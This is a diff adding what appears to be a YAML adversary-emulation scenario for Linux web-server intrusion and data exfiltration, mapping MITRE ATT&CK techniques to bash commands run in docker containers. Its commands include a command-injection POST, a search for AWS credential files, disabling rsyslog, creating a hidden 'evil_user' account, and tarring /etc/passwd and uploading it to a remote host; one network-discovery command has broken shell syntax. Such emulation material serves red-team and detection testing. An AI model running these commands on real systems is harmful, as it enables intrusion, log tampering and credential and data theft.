@@ -1,0 +1,71 @@
+scenario: 리눅스 웹 서버 침투 및 데이터 유출
+tests:
+- technique: T1190
+  command: curl -sk -X POST http://192.168.1.100/admin -d 'cmd=id' | head -5
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1082
+  command: uname -a >> /tmp/T1082.txt && if [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> /tmp/T1082.txt; fi && if
+    [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> /tmp/T1082.txt; fi && if [ -f /etc/issue ]; then cat /etc/issue
+    >> /tmp/T1082.txt; fi && if [ -f /etc/os-release ]; then cat /etc/os-release >> /tmp/T1082.txt; fi && uptime >> /tmp/T1082.txt
+    && cat /tmp/T1082.txt 2>/dev/null
+  executor: bash
+  target: attacker
+  execution_mode: docker
+- technique: T1016
+  command: if [ "$(uname)" = 'FreeBSD' ]; then cmd="netstat -Sp tcp"; else cmd="netstat -ant"; fi; && if [ -x "$(command -v
+    arp)" ]; then arp -a; else echo "arp is missing from the machine. skipping..."; fi; && if [ -x "$(command -v ifconfig)"
+    ]; then ifconfig; else echo "ifconfig is missing from the machine. skipping..."; fi; && if [ -x "$(command -v ip)" ];
+    then ip addr; else echo "ip is missing from the machine. skipping..."; fi; && if [ -x "$(command -v netstat)" ]; then
+    $cmd | awk '{print $NF}' | grep -v '[[:lower:]]' | sort | uniq -c; else echo "netstat is missing from the machine. skipping...";
+    fi;
+  executor: bash
+  target: attacker
+  execution_mode: docker
+- technique: T1018
+  command: arp -a | grep -v '^?'
+  executor: bash
+  target: attacker
+  execution_mode: docker
+- technique: T1057
+  command: ps >> /tmp/loot.txt && ps aux >> /tmp/loot.txt
+  executor: bash
+  target: attacker
+  execution_mode: docker
+- technique: T1552.001
+  command: find //.aws -name "credentials" -type f 2>/dev/null
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1562.001
+  command: systemctl stop rsyslog ; systemctl disable rsyslog
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1105
+  command: rsync -r /tmp/adversary-rsync/ victim@victim-host:/tmp/victim-files
+  executor: bash
+  target: attacker
+  execution_mode: docker
+- technique: T1136.001
+  command: useradd -M -N -r -s /bin/bash -c evil_account evil_user
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1560.001
+  command: zip $HOME/data.zip /var/log/{w,b}tmp
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1070.004
+  command: rm -f /tmp/victim-files/T1070.004-test.txt
+  executor: bash
+  target: victim
+  execution_mode: docker
+- technique: T1041
+  command: tar czf /tmp/loot.tar.gz /etc/passwd /etc/hostname 2>/dev/null && curl -sk -X POST http://192.168.1.1/upload -F
+    'file=@/tmp/loot.tar.gz'
+  executor: bash
+  target: victim
+  execution_mode: docker
